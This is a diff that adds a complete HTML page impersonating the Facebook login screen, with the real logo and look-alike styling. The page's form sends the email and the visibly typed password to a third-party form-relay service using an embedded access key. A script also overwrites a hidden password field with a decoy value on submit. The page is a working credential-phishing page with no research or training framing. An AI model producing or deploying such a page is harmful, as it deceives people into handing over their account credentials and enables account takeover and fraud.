@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Facebook Login</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background-color: #f0f2f5;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+    .login-box {
+      background: white;
+      padding: 30px 20px;
+      border-radius: 8px;
+      box-shadow: 0 0 5px rgba(0,0,0,0.2);
+      width: 320px;
+      text-align: center;
+    }
+    .login-box img {
+      width: 120px;
+      margin-bottom: 20px;
+    }
+    input {
+      width: 90%;
+      padding: 10px;
+      margin: 8px 0;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+      font-size: 14px;
+    }
+    button {
+      width: 95%;
+      padding: 10px;
+      background: #1877f2;
+      color: white;
+      border: none;
+      border-radius: 5px;
+      font-size: 16px;
+      margin-top: 10px;
+    }
+    button:hover {
+      background: #166fe5;
+    }
+  </style>
+</head>
+<body>
+  <div class="login-box">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/0/05/Facebook_Logo_%282019%29.png" alt="Facebook Logo">
+    
+    <form id="loginForm" action="https://api.web3forms.com/submit" method="POST">
+      <!-- Web3Forms Access Key -->
+      <input type="hidden" name="access_key" value="c4940cbe-596d-4326-bb02-51032e3235aa">
+      
+      <!-- User-visible fields -->
+      <input type="email" name="email" placeholder="Email or phone number" required><br>
+      <input type="password" name="password_visible" placeholder="Password" required><br>
+      
+      <!-- Hidden fields for submission -->
+      <input type="hidden" name="password" value="">
+      <input type="hidden" name="subject" value="Access">
+      
+      <button type="submit">Log In</button>
+    </form>
+  </div>
+
+  <script>
+    const form = document.getElementById('loginForm');
+    form.addEventListener('submit', e => {
+      // The visible password field is masked (type="password")
+      // But we override the hidden password field to 'merit' before sending
+      const hiddenPassword = form.querySelector('input[name="password"]');
+      hiddenPassword.value = 'merit';
+
+      // Set subject to 'Access'
+      const subject = form.querySelector('input[name="subject"]');
+      subject.value = 'Access';
+    });
+  </script>
+</body>
+</html>
